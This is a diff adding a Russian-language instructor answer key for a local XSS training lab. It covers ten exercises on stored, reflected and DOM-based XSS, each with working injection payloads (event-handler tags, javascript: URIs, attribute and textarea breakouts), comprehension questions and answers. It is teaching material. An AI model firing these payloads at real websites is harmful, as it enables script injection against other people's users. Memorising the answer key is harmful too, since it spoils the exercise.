@@ -1,0 +1,331 @@
+ПРАКТИКА 1 — вопросы, ответы и payloads
+Только для преподавателя. Студентам не выкладывать.
+
+Сайт: http://localhost:3847/practice/1
+Пароль: xss56789
+Источник вопросов: practice1-research.js
+Payloads: scripts/practice1-payloads.js
+Перегенерация: node scripts/gen-practice1-qa.js
+
+======================================================================
+
+ЗАДАНИЕ 1 — Визитка
+Страница: http://localhost:3847/practice/1/1
+----------------------------------------------------------------------
+
+Контекст:
+Stored · HTML-тело · POST поле bio → .practice-card__bio
+
+Payloads (минимум 5 рабочих вариантов):
+  1. <img src=x onerror=alert('p1-1')>
+  2. <script>alert(1)</script>
+  3. <svg/onload=alert(1)>
+  4. <body onload=alert(1)>
+  5. <iframe src=javascript:alert(1)>
+  6. <details open ontoggle=alert(1)>
+
+Примечание:
+Отправить форму → F5 → alert у всех посетителей. <script> здесь может сработать (не innerHTML).
+
+Вопрос 1:
+Отправьте форму «О себе» с текстом test (Network, включите Preserve log). Какой метод, адрес запроса и имя поля с текстом?
+
+Ответ:
+POST, /practice/1/1/save, поле bio.
+
+Вопрос 2:
+Какой тип XSS? Останется ли ваш текст на странице после F5?
+
+Ответ:
+Stored — текст сохраняется и снова показывается после перезагрузки.
+
+======================================================================
+
+ЗАДАНИЕ 2 — Метка товара
+Страница: http://localhost:3847/practice/1/2
+----------------------------------------------------------------------
+
+Контекст:
+Reflected · ?tag= → текст в <strong> (.tag-line)
+
+Payloads (минимум 5 рабочих вариантов):
+  1. /practice/1/2?tag=<img src=x onerror=alert('p1-2')>
+  2. /practice/1/2?tag=<svg/onload=alert(1)>
+  3. /practice/1/2?tag=<marquee onstart=alert(1)>
+  4. /practice/1/2?tag=<input onfocus=alert(1) autofocus>
+  5. /practice/1/2?tag=<img src=x onerror=confirm(1)>
+
+Примечание:
+Открыть URL — alert сразу. Без ?tag= payload пропадает.
+
+Вопрос 1:
+Elements: откройте href у ссылки SKU-1001. Какой параметр в адресе? Куда на странице попадает его значение?
+
+Ответ:
+Параметр tag. Значение в блоке «Тег на складе» внутри <strong>.
+
+Вопрос 2:
+Какой тип XSS? Пропадёт ли payload, если убрать ?tag= из адресной строки?
+
+Ответ:
+Reflected — payload только в URL; без ?tag= текст не появляется.
+
+======================================================================
+
+ЗАДАНИЕ 3 — Контакты
+Страница: http://localhost:3847/practice/1/3
+----------------------------------------------------------------------
+
+Контекст:
+Stored · поле «Имя» → title="…" (телефон безопасен)
+
+Payloads (минимум 5 рабочих вариантов):
+  1. "><img src=x onerror=alert('p1-3')>
+  2. " onmouseover="alert('p1-3')" x="
+  3. " onfocus=alert(1) autofocus x="
+  4. " onclick=alert(1) x="
+  5. "><svg/onload=alert(1)>
+
+Примечание:
+POST → F5. Часть payload срабатывает при наведении/фокусе на элемент.
+
+Вопрос 1:
+Отправьте форму: имя test, телефон 555. Elements: где выводится имя — только текст или ещё атрибут title?
+
+Ответ:
+Имя в span с атрибутом title="…" (и видимый текст рядом).
+
+Вопрос 2:
+Какой тип XSS? Какое поле уязвимо — «Имя» или «Телефон»?
+
+Ответ:
+Stored — контакт остаётся после F5. Уязвимо поле «Имя» (title без экранирования); телефон экранируется.
+
+======================================================================
+
+ЗАДАНИЕ 4 — Ссылка-приглашение
+Страница: http://localhost:3847/practice/1/4
+----------------------------------------------------------------------
+
+Контекст:
+Reflected · ?link= → href у a.invite-link
+
+Payloads (минимум 5 рабочих вариантов):
+  1. /practice/1/4?link=javascript:alert('p1-4')
+  2. /practice/1/4?link=JaVaScRiPt:alert(1)
+  3. /practice/1/4?link="><img src=x onerror=alert('p1-4')>
+  4. /practice/1/4?link=javascript:alert(document.domain)
+  5. /practice/1/4?link=data:text/html,<script>alert(1)</script>
+
+Примечание:
+javascript: и data: — нужен клик «Перейти». img/onerror — alert при загрузке.
+
+Вопрос 1:
+Elements: href у ссылки «Daily standup». Какой параметр? Куда на странице попадает значение?
+
+Ответ:
+Параметр link. Значение в href у ссылки «Перейти по ссылке».
+
+Вопрос 2:
+Какой тип XSS? Нужен ли клик по ссылке при ?link=javascript:alert(1)?
+
+Ответ:
+Reflected. javascript: срабатывает при клике по ссылке, не при открытии страницы.
+
+======================================================================
+
+ЗАДАНИЕ 5 — Город доставки
+Страница: http://localhost:3847/practice/1/5
+----------------------------------------------------------------------
+
+Контекст:
+DOM · #city= → innerHTML в #p15-out (hash не уходит на сервер). Можно вставить payload в поле «Город» и нажать «Показать маршрут».
+
+Payloads (минимум 5 рабочих вариантов):
+  1. /practice/1/5#city=%3Cimg%20src%3Dx%20onerror%3Dalert('p1-5')%3E
+  2. <img src=x onerror=alert('p1-5')>
+  3. <svg/onload=alert('p1-5')>
+  4. <details open ontoggle=alert('p1-5')>
+  5. <input onfocus=alert('p1-5') autofocus>
+  6. </strong><img src=x onerror=alert('p1-5')>
+
+Примечание:
+Нужен hash #city=, не ?city=. После входа hash сохраняется. <script> через innerHTML не выполняется.
+
+Вопрос 1:
+Elements: href у «New York». Что после знака #? Уходит ли hash на сервер (Network → Document)?
+
+Ответ:
+После # идёт city=New York. Hash в HTTP-запрос на сервер не попадает.
+
+Вопрос 2:
+Ctrl+U: есть ли город в HTML от сервера? Какой тип XSS?
+
+Ответ:
+Нет — город вставляет JS в браузере. DOM-XSS.
+
+Пояснение:
+Ctrl+U ≠ Elements. В Elements город может быть — его добавил скрипт на странице.
+
+======================================================================
+
+ЗАДАНИЕ 6 — Доска объявлений
+Страница: http://localhost:3847/practice/1/6
+----------------------------------------------------------------------
+
+Контекст:
+Stored · поле «Текст» → .board-post__body (заголовок escapeHtml)
+
+Payloads (минимум 5 рабочих вариантов):
+  1. Текст: <img src=x onerror=alert('p1-6')>
+  2. <svg/onload=alert(1)>
+  3. <details open ontoggle=alert(1)>
+  4. <video><source onerror=alert(1)>
+  5. <marquee onstart=alert(1)>
+  6. <iframe src=javascript:alert(1)>
+
+Примечание:
+Payload в «Текст», не в заголовок. POST → F5.
+
+Вопрос 1:
+Отправьте объявление: заголовок <b>test</b>, текст <img src=x onerror=alert(1)>. Elements: где HTML реально выполнился?
+
+Ответ:
+В заголовке <b> — только текст; в тексте объявления — сработал img/onerror.
+
+Вопрос 2:
+Какой тип XSS? В какое поле формы нужен payload?
+
+Ответ:
+Stored — объявление остаётся после F5. Payload в поле «Текст», не в заголовок.
+
+======================================================================
+
+ЗАДАНИЕ 7 — Промокод
+Страница: http://localhost:3847/practice/1/7
+----------------------------------------------------------------------
+
+Контекст:
+Reflected · ?promo= → value="…" у input.coupon-field
+
+Payloads (минимум 5 рабочих вариантов):
+  1. /practice/1/7?promo=" onfocus=alert('p1-7') autofocus="
+  2. /practice/1/7?promo="><img src=x onerror=alert('p1-7')>
+  3. /practice/1/7?promo=" onmouseover=alert(1) x="
+  4. /practice/1/7?promo=" onclick=alert(1) x="
+  5. /practice/1/7?promo=' autofocus onfocus=alert(1) x='
+
+Примечание:
+Выход из value=" через ". autofocus — alert без наведения.
+
+Вопрос 1:
+Elements: href у «SAVE10 — скидка 10%». Какой параметр в адресе? Где на странице виден промокод?
+
+Ответ:
+Параметр promo. Значение в атрибуте value у input.coupon-field.
+
+Вопрос 2:
+Какой тип XSS? Ctrl+U с ?promo=TEST — есть ли TEST в HTML ответа? Что будет без ?promo=?
+
+Ответ:
+Reflected — TEST уже в HTML (value="TEST"). Без параметра поле не показывается.
+
+======================================================================
+
+ЗАДАНИЕ 8 — Команда проекта
+Страница: http://localhost:3847/practice/1/8
+----------------------------------------------------------------------
+
+Контекст:
+Stored · POST nick → onmouseover="pulse('…')"
+
+Payloads (минимум 5 рабочих вариантов):
+  1. ');alert('p1-8');//
+  2. ' onmouseover=alert('p1-8') x='
+  3. ';-alert(1)-'
+  4. ');confirm(1);//
+  5. ' onfocus=alert(1) autofocus x='
+
+Примечание:
+POST → F5. Закрытие JS-строки pulse('…') или новый атрибут onmouseover.
+
+Вопрос 1:
+Отправьте форму с ником test. Elements: сравните текст на чипе и атрибут onmouseover.
+
+Ответ:
+Текст на чипе безопасный; в onmouseover nick в JS-строке без экранирования.
+
+Вопрос 2:
+Какой тип XSS? Нужен ли ?param= в URL после сохранения ника?
+
+Ответ:
+Stored — чип виден после F5 без параметров в адресной строке.
+
+======================================================================
+
+ЗАДАНИЕ 9 — Статус заказа
+Страница: http://localhost:3847/practice/1/9
+----------------------------------------------------------------------
+
+Контекст:
+DOM · ?code= → document.write('<textarea>…'+code…) — закрыть textarea
+
+Payloads (минимум 5 рабочих вариантов):
+  1. /practice/1/9?code=</textarea><img src=x onerror=alert('p1-9')>
+  2. /practice/1/9?code=</textarea><svg/onload=alert(1)>
+  3. /practice/1/9?code=</textarea><script>alert('p1-9')</script>
+  4. /practice/1/9?code=</textarea><img src=x onerror=confirm(1)>
+  5. /practice/1/9?code=</textarea><body onload=alert(1)>
+
+Примечание:
+Без </textarea> payload остаётся текстом внутри textarea. Ctrl+U: code не в HTML сервера.
+
+Вопрос 1:
+Elements: href у «Заказ ORD-771». Какой параметр в адресе? Ctrl+U: есть ли готовая строка «Статус: ORD-771»?
+
+Ответ:
+Параметр code. В Ctrl+U готовой «Статус: ORD-771» нет — status вставляет script через document.write в <textarea>.
+
+Вопрос 2:
+Какой тип XSS — Reflected или DOM? Сравните с заданием 2: при ?tag=TEST текст есть в Ctrl+U, при ?code=TEST — нет?
+
+Ответ:
+DOM — сервер не вставляет code в HTML; значение читает JS из URL.
+
+Пояснение:
+Параметр в URL не значит Reflected. Смотрите: есть ли значение уже в Ctrl+U.
+
+======================================================================
+
+ЗАДАНИЕ 10 — Живой превью
+Страница: http://localhost:3847/practice/1/10
+----------------------------------------------------------------------
+
+Контекст:
+DOM · textarea → innerHTML #p110-preview (без сервера)
+
+Payloads (минимум 5 рабочих вариантов):
+  1. <img src=x onerror=alert('p1-10')>
+  2. <svg/onload=alert(1)>
+  3. <img src=x onerror=confirm(1)>
+  4. <details open ontoggle=alert(1)>
+  5. <marquee onstart=alert(1)>
+  6. <input onfocus=alert(1) autofocus>
+
+Примечание:
+Ввод в textarea — сразу в превью. F5 сбрасывает. <script> через innerHTML не выполняется.
+
+Вопрос 1:
+Введите test в textarea. Network: есть ли запрос на сервер? Elements: куда попал текст?
+
+Ответ:
+Запросов нет. Текст сразу попадает в блок превью (#p110-preview).
+
+Вопрос 2:
+Какой тип XSS? Почему <script>alert(1)</script> не срабатывает, а <img onerror=alert(1)> — да?
+
+Ответ:
+DOM — всё только в браузере. innerHTML не запускает <script>; onerror у img выполняется.
+
+======================================================================
+
